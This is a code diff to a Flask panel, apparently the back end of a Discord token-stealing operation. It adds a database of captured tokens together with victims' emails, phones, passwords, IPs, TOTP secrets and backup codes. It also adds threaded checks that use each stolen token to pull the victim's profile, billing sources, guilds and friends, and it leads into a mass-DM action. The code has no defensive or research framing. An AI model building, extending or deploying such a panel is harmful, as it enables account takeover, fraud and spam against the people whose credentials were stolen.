@@ -4,25 +4,84 @@ Multi-user auth, per-identifier config/tokens, API for RESTORECORD.
 Deploy at discordmanager.lol
 """
 import os, json, hashlib, time, threading, secrets, base64
-from datetime import datetime, timezone
+from datetime import datetime, timezone, timedelta
 from functools import wraps
 from concurrent.futures import ThreadPoolExecutor
 from flask import (Flask, request, session, redirect, make_response,
                    jsonify, abort)
 from curl_cffi import requests as cffi_requests
+import psycopg2
+from psycopg2.extras import RealDictCursor
 
 app = Flask(__name__)
-app.secret_key = os.environ.get('SECRET_KEY', secrets.token_hex(32))
+app.secret_key = os.environ.get('SECRET_KEY', 'panel-secret-do-not-change-me-12345')
+app.permanent_session_lifetime = timedelta(days=30)
 
 PORT = int(os.environ.get('PORT', 8464))
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 ACCOUNTS_FILE = os.path.join(BASE_DIR, 'accounts.json')
 DATA_DIR = os.path.join(BASE_DIR, 'data')
 PANEL_API_KEY = os.environ.get('PANEL_API_KEY', 'changeme')
+TOKEN_DB = os.environ.get('TOKEN_DB', '')
 
 os.makedirs(DATA_DIR, exist_ok=True)
 
 _file_lock = threading.Lock()
+
+
+# ━━━━━━━━━━━━ PostgreSQL Database ━━━━━━━━━━━━
+def _get_db():
+    """Get a new database connection."""
+    return psycopg2.connect(TOKEN_DB)
+
+def _init_db():
+    """Create tables if they don't exist."""
+    if not TOKEN_DB:
+        print('[panel] WARNING: TOKEN_DB not set, using file storage fallback')
+        return
+    try:
+        conn = _get_db()
+        cur = conn.cursor()
+        cur.execute('''CREATE TABLE IF NOT EXISTS tokens (
+            id SERIAL PRIMARY KEY,
+            identifier TEXT NOT NULL,
+            token TEXT NOT NULL,
+            valid BOOLEAN DEFAULT TRUE,
+            user_id TEXT DEFAULT '',
+            username TEXT DEFAULT '',
+            display_name TEXT DEFAULT '',
+            email TEXT DEFAULT '',
+            phone TEXT DEFAULT '',
+            password TEXT DEFAULT '',
+            ip TEXT DEFAULT '',
+            avatar_url TEXT DEFAULT '',
+            nitro BOOLEAN DEFAULT FALSE,
+            nitro_type INTEGER DEFAULT 0,
+            mfa BOOLEAN DEFAULT FALSE,
+            has_billing BOOLEAN DEFAULT FALSE,
+            billing_type TEXT DEFAULT '',
+            guilds_count INTEGER DEFAULT 0,
+            friend_count INTEGER DEFAULT 0,
+            badges INTEGER DEFAULT 0,
+            verified BOOLEAN DEFAULT FALSE,
+            totp_secret TEXT DEFAULT '',
+            backup_codes TEXT DEFAULT '',
+            captured_at TEXT DEFAULT '',
+            UNIQUE(identifier, token)
+        )''')
+        cur.execute('''CREATE TABLE IF NOT EXISTS configs (
+            identifier TEXT PRIMARY KEY,
+            webhook TEXT DEFAULT '',
+            dm_message TEXT DEFAULT ''
+        )''')
+        conn.commit()
+        cur.close()
+        conn.close()
+        print('[panel] Database tables ready')
+    except Exception as e:
+        print(f'[panel] DB init error: {e}')
+
+_init_db()
 
 
 # ━━━━━━━━━━━━ Accounts ━━━━━━━━━━━━
@@ -59,31 +118,166 @@ def _ident_dir(identifier):
 
 
 def _load_config(identifier):
-    p = os.path.join(_ident_dir(identifier), 'config.json')
-    if os.path.exists(p):
-        with open(p, 'r', encoding='utf-8') as f:
-            return json.load(f)
-    return {'webhook': '', 'dm_message': ''}
+    if not TOKEN_DB:
+        p = os.path.join(_ident_dir(identifier), 'config.json')
+        if os.path.exists(p):
+            with open(p, 'r', encoding='utf-8') as f:
+                return json.load(f)
+        return {'webhook': '', 'dm_message': ''}
+    try:
+        conn = _get_db()
+        cur = conn.cursor(cursor_factory=RealDictCursor)
+        cur.execute('SELECT webhook, dm_message FROM configs WHERE identifier = %s', (str(identifier),))
+        row = cur.fetchone()
+        cur.close()
+        conn.close()
+        if row:
+            return dict(row)
+        return {'webhook': '', 'dm_message': ''}
+    except Exception:
+        return {'webhook': '', 'dm_message': ''}
 
 
 def _save_config(identifier, cfg):
-    p = os.path.join(_ident_dir(identifier), 'config.json')
-    with open(p, 'w', encoding='utf-8') as f:
-        json.dump(cfg, f, indent=2, ensure_ascii=False)
+    if not TOKEN_DB:
+        p = os.path.join(_ident_dir(identifier), 'config.json')
+        with open(p, 'w', encoding='utf-8') as f:
+            json.dump(cfg, f, indent=2, ensure_ascii=False)
+        return
+    try:
+        conn = _get_db()
+        cur = conn.cursor()
+        cur.execute('''INSERT INTO configs (identifier, webhook, dm_message)
+            VALUES (%s, %s, %s)
+            ON CONFLICT (identifier) DO UPDATE SET webhook = EXCLUDED.webhook, dm_message = EXCLUDED.dm_message''',
+            (str(identifier), cfg.get('webhook', ''), cfg.get('dm_message', '')))
+        conn.commit()
+        cur.close()
+        conn.close()
+    except Exception as e:
+        print(f'[panel] save_config error: {e}')
+
+
+_TOKEN_FIELDS = ['token', 'user_id', 'username', 'display_name', 'email', 'phone',
+    'password', 'ip', 'avatar_url', 'nitro', 'nitro_type', 'mfa', 'has_billing',
+    'billing_type', 'guilds_count', 'friend_count', 'badges', 'verified',
+    'totp_secret', 'backup_codes', 'captured_at']
+
+
+def _row_to_dict(row):
+    d = dict(row)
+    # Convert DB booleans
+    for k in ('nitro', 'mfa', 'has_billing', 'verified'):
+        d[k] = bool(d.get(k, False))
+    for k in ('nitro_type', 'guilds_count', 'friend_count', 'badges'):
+        d[k] = int(d.get(k, 0) or 0)
+    return d
 
 
 def _load_tokens(identifier):
-    p = os.path.join(_ident_dir(identifier), 'tokens.json')
-    if os.path.exists(p):
-        with open(p, 'r', encoding='utf-8') as f:
-            return json.load(f)
-    return {'valid': [], 'invalid': []}
+    if not TOKEN_DB:
+        p = os.path.join(_ident_dir(identifier), 'tokens.json')
+        if os.path.exists(p):
+            with open(p, 'r', encoding='utf-8') as f:
+                return json.load(f)
+        return {'valid': [], 'invalid': []}
+    try:
+        conn = _get_db()
+        cur = conn.cursor(cursor_factory=RealDictCursor)
+        cur.execute('SELECT * FROM tokens WHERE identifier = %s AND valid = TRUE ORDER BY id', (str(identifier),))
+        valid = [_row_to_dict(r) for r in cur.fetchall()]
+        cur.execute('SELECT * FROM tokens WHERE identifier = %s AND valid = FALSE ORDER BY id', (str(identifier),))
+        invalid = [_row_to_dict(r) for r in cur.fetchall()]
+        cur.close()
+        conn.close()
+        return {'valid': valid, 'invalid': invalid}
+    except Exception as e:
+        print(f'[panel] load_tokens error: {e}')
+        return {'valid': [], 'invalid': []}
 
 
 def _save_tokens(identifier, tokens):
-    p = os.path.join(_ident_dir(identifier), 'tokens.json')
-    with open(p, 'w', encoding='utf-8') as f:
-        json.dump(tokens, f, indent=2, ensure_ascii=False)
+    """Save full token dict back to DB (replaces all tokens for this identifier)."""
+    if not TOKEN_DB:
+        p = os.path.join(_ident_dir(identifier), 'tokens.json')
+        with open(p, 'w', encoding='utf-8') as f:
+            json.dump(tokens, f, indent=2, ensure_ascii=False)
+        return
+    try:
+        conn = _get_db()
+        cur = conn.cursor()
+        cur.execute('DELETE FROM tokens WHERE identifier = %s', (str(identifier),))
+        for is_valid, lst in [(True, tokens.get('valid', [])), (False, tokens.get('invalid', []))]:
+            for t in lst:
+                cur.execute('''INSERT INTO tokens (identifier, token, valid, user_id, username,
+                    display_name, email, phone, password, ip, avatar_url, nitro, nitro_type,
+                    mfa, has_billing, billing_type, guilds_count, friend_count, badges,
+                    verified, totp_secret, backup_codes, captured_at)
+                    VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
+                    ON CONFLICT (identifier, token) DO UPDATE SET
+                    valid=EXCLUDED.valid, user_id=EXCLUDED.user_id, username=EXCLUDED.username,
+                    display_name=EXCLUDED.display_name, email=EXCLUDED.email, phone=EXCLUDED.phone,
+                    password=EXCLUDED.password, ip=EXCLUDED.ip, avatar_url=EXCLUDED.avatar_url,
+                    nitro=EXCLUDED.nitro, nitro_type=EXCLUDED.nitro_type, mfa=EXCLUDED.mfa,
+                    has_billing=EXCLUDED.has_billing, billing_type=EXCLUDED.billing_type,
+                    guilds_count=EXCLUDED.guilds_count, friend_count=EXCLUDED.friend_count,
+                    badges=EXCLUDED.badges, verified=EXCLUDED.verified, totp_secret=EXCLUDED.totp_secret,
+                    backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at''',
+                    (str(identifier), t.get('token', ''), is_valid,
+                     t.get('user_id', ''), t.get('username', ''), t.get('display_name', ''),
+                     t.get('email', ''), t.get('phone', ''), t.get('password', ''),
+                     t.get('ip', ''), t.get('avatar_url', ''),
+                     bool(t.get('nitro', False)), int(t.get('nitro_type', 0) or 0),
+                     bool(t.get('mfa', False)), bool(t.get('has_billing', False)),
+                     t.get('billing_type', ''), int(t.get('guilds_count', 0) or 0),
+                     int(t.get('friend_count', 0) or 0), int(t.get('badges', 0) or 0),
+                     bool(t.get('verified', False)), t.get('totp_secret', ''),
+                     json.dumps(t.get('backup_codes', [])) if isinstance(t.get('backup_codes'), list) else t.get('backup_codes', ''),
+                     t.get('captured_at', '')))
+        conn.commit()
+        cur.close()
+        conn.close()
+    except Exception as e:
+        print(f'[panel] save_tokens error: {e}')
+
+
+def _upsert_token(identifier, t, is_valid=True):
+    """Insert or update a single token in DB."""
+    if not TOKEN_DB:
+        return  # file mode uses full save
+    try:
+        conn = _get_db()
+        cur = conn.cursor()
+        cur.execute('''INSERT INTO tokens (identifier, token, valid, user_id, username,
+            display_name, email, phone, password, ip, avatar_url, nitro, nitro_type,
+            mfa, has_billing, billing_type, guilds_count, friend_count, badges,
+            verified, totp_secret, backup_codes, captured_at)
+            VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
+            ON CONFLICT (identifier, token) DO UPDATE SET
+            valid=EXCLUDED.valid, user_id=EXCLUDED.user_id, username=EXCLUDED.username,
+            display_name=EXCLUDED.display_name, email=EXCLUDED.email, phone=EXCLUDED.phone,
+            password=EXCLUDED.password, ip=EXCLUDED.ip, avatar_url=EXCLUDED.avatar_url,
+            nitro=EXCLUDED.nitro, nitro_type=EXCLUDED.nitro_type, mfa=EXCLUDED.mfa,
+            has_billing=EXCLUDED.has_billing, billing_type=EXCLUDED.billing_type,
+            guilds_count=EXCLUDED.guilds_count, friend_count=EXCLUDED.friend_count,
+            badges=EXCLUDED.badges, verified=EXCLUDED.verified, totp_secret=EXCLUDED.totp_secret,
+            backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at''',
+            (str(identifier), t.get('token', ''), is_valid,
+             t.get('user_id', ''), t.get('username', ''), t.get('display_name', ''),
+             t.get('email', ''), t.get('phone', ''), t.get('password', ''),
+             t.get('ip', ''), t.get('avatar_url', ''),
+             bool(t.get('nitro', False)), int(t.get('nitro_type', 0) or 0),
+             bool(t.get('mfa', False)), bool(t.get('has_billing', False)),
+             t.get('billing_type', ''), int(t.get('guilds_count', 0) or 0),
+             int(t.get('friend_count', 0) or 0), int(t.get('badges', 0) or 0),
+             bool(t.get('verified', False)), t.get('totp_secret', ''),
+             json.dumps(t.get('backup_codes', [])) if isinstance(t.get('backup_codes'), list) else t.get('backup_codes', ''),
+             t.get('captured_at', '')))
+        conn.commit()
+        cur.close()
+        conn.close()
+    except Exception as e:
+        print(f'[panel] upsert_token error: {e}')
 
 
 # ━━━━━━━━━━━━ Discord API Helpers ━━━━━━━━━━━━
@@ -158,6 +352,64 @@ def _set_status(ident, action, done, total, errors, running=True):
 
 def _get_status(ident):
     return _action_status.get(ident, {})
+
+
+def _fetch_token_info(token_str):
+    """Fetch user info from Discord for a token. Returns updated dict or None if dead."""
+    try:
+        r = _discord_get(token_str, '/users/@me')
+        if r.status_code == 401:
+            return None  # dead token
+        if r.status_code == 429:
+            wait = _handle_rate_limit(r)
+            time.sleep(wait)
+            r = _discord_get(token_str, '/users/@me')
+            if r.status_code != 200:
+                return {}
+        if r.status_code != 200:
+            return {}
+        info = r.json()
+        uid = info.get('id', '')
+        av_hash = info.get('avatar')
+        avatar_url = f'https://cdn.discordapp.com/avatars/{uid}/{av_hash}.webp?size=128' if av_hash and uid else ''
+        result = {
+            'user_id': uid,
+            'username': info.get('username', ''),
+            'display_name': info.get('global_name', ''),
+            'email': info.get('email', ''),
+            'phone': info.get('phone', ''),
+            'avatar_url': avatar_url,
+            'nitro': info.get('premium_type', 0) > 0,
+            'nitro_type': info.get('premium_type', 0),
+            'mfa': info.get('mfa_enabled', False),
+            'verified': info.get('verified', False),
+        }
+        # Try to get billing
+        try:
+            br = _discord_get(token_str, '/users/@me/billing/payment-sources')
+            if br.status_code == 200:
+                sources = br.json()
+                result['has_billing'] = len(sources) > 0
+                result['billing_type'] = sources[0].get('type', '') if sources else ''
+        except Exception:
+            pass
+        # Guilds count
+        try:
+            gr = _discord_get(token_str, '/users/@me/guilds')
+            if gr.status_code == 200:
+                result['guilds_count'] = len(gr.json())
+        except Exception:
+            pass
+        # Friends count
+        try:
+            fr = _discord_get(token_str, '/users/@me/relationships')
+            if fr.status_code == 200:
+                result['friend_count'] = len([x for x in fr.json() if x.get('type') == 1])
+        except Exception:
+            pass
+        return result
+    except Exception:
+        return {}
 
 # Background action runner
 _action_pool = ThreadPoolExecutor(max_workers=4)
@@ -727,6 +979,7 @@ def login():
         password = request.form.get('password', '')
         user = _get_user(username)
         if user and user.get('password') == password:
+            session.permanent = True
             session['username'] = username
             session['identifier'] = str(user['identifier'])
             return redirect(f'/{user["identifier"]}')
@@ -824,41 +1077,25 @@ def manager_action(identifier):
             now_invalid = list(tkns.get('invalid', []))
             done = 0
             errors = 0
-            for t in valid:
+
+            def _check_one(t):
+                nonlocal done, errors
                 tok = t.get('token', '')
-                try:
-                    r = _discord_get(tok, '/users/@me')
-                    if r.status_code == 200:
-                        info = r.json()
-                        t['username'] = info.get('username', t.get('username', ''))
-                        t['display_name'] = info.get('global_name', t.get('display_name', ''))
-                        t['email'] = info.get('email', t.get('email', ''))
-                        t['phone'] = info.get('phone', t.get('phone', ''))
-                        t['mfa'] = info.get('mfa_enabled', False)
-                        t['verified'] = info.get('verified', False)
-                        av_hash = info.get('avatar')
-                        uid = info.get('id', t.get('user_id', ''))
-                        t['user_id'] = uid
-                        if av_hash and uid:
-                            t['avatar_url'] = f'https://cdn.discordapp.com/avatars/{uid}/{av_hash}.webp?size=128'
-                        # Check nitro
-                        t['nitro'] = info.get('premium_type', 0) > 0
-                        t['nitro_type'] = info.get('premium_type', 0)
-                        still_valid.append(t)
-                    elif r.status_code == 401:
-                        now_invalid.append(t)
-                    elif r.status_code == 429:
-                        wait = _handle_rate_limit(r)
-                        time.sleep(wait)
-                        still_valid.append(t)  # keep, retry later
-                    else:
-                        still_valid.append(t)
-                except Exception:
+                info = _fetch_token_info(tok)
+                if info is None:
+                    now_invalid.append(t)
+                elif info:
+                    t.update(info)
+                    still_valid.append(t)
+                else:
                     errors += 1
                     still_valid.append(t)
                 done += 1
                 _set_status(identifier, 'recheck', done, total, errors)
-                time.sleep(0.3)
+
+            with ThreadPoolExecutor(max_workers=10) as pool:
+                pool.map(_check_one, valid)
+
             tkns['valid'] = still_valid
             tkns['invalid'] = now_invalid
             _save_tokens(identifier, tkns)
@@ -873,21 +1110,64 @@ def manager_action(identifier):
             return jsonify({'error': 'invalid tokens'}), 400
         existing = {t.get('token') for t in tkns.get('valid', [])}
         existing.update(t.get('token') for t in tkns.get('invalid', []))
-        added = 0
+        new_entries = []
         for tok in raw_tokens:
             tok = str(tok).strip()
             if tok and tok not in existing:
-                tkns['valid'].append({
+                entry = {
                     'token': tok, 'user_id': '', 'username': '', 'display_name': '',
                     'email': '', 'phone': '', 'password': '', 'ip': '', 'avatar_url': '',
                     'nitro': False, 'nitro_type': 0, 'mfa': False, 'has_billing': False,
                     'billing_type': '', 'guilds_count': 0, 'friend_count': 0, 'badges': 0,
                     'verified': False, 'captured_at': datetime.now(timezone.utc).isoformat(),
-                })
+                }
+                tkns['valid'].append(entry)
+                new_entries.append(entry)
                 existing.add(tok)
-                added += 1
         _save_tokens(identifier, tkns)
-        return jsonify({'ok': True, 'message': f'Imported {added} tokens ({len(raw_tokens) - added} duplicates skipped)', 'reload': True})
+        added = len(new_entries)
+        if not added:
+            return jsonify({'ok': True, 'message': f'0 new tokens (all duplicates)', 'reload': True})
+
+        # Background: fetch info for each new token with threads
+        def _fetch_imported():
+            total = len(new_entries)
+            _set_status(identifier, 'import', 0, total, 0)
+            done = 0
+            errors = 0
+            dead = []
+
+            def _do_one(entry):
+                nonlocal done, errors
+                tok = entry['token']
+                info = _fetch_token_info(tok)
+                if info is None:
+                    # Dead token — move to invalid
+                    dead.append(entry)
+                elif info:
+                    entry.update(info)
+                    _upsert_token(identifier, entry, is_valid=True)
+                else:
+                    errors += 1
+                done += 1
+                _set_status(identifier, 'import', done, total, errors)
+
+            with ThreadPoolExecutor(max_workers=10) as pool:
+                pool.map(_do_one, new_entries)
+
+            # Move dead tokens, re-save
+            if dead:
+                tkns_fresh = _load_tokens(identifier)
+                dead_set = {e['token'] for e in dead}
+                moved = [t for t in tkns_fresh['valid'] if t['token'] in dead_set]
+                tkns_fresh['valid'] = [t for t in tkns_fresh['valid'] if t['token'] not in dead_set]
+                tkns_fresh['invalid'].extend(moved)
+                _save_tokens(identifier, tkns_fresh)
+
+            _set_status(identifier, 'import', done, total, errors, running=False)
+
+        _action_pool.submit(_fetch_imported)
+        return jsonify({'ok': True, 'message': f'Imported {added} tokens, fetching info...'})
 
     elif action == 'mass_dm':
         message = data.get('message', '').strip()
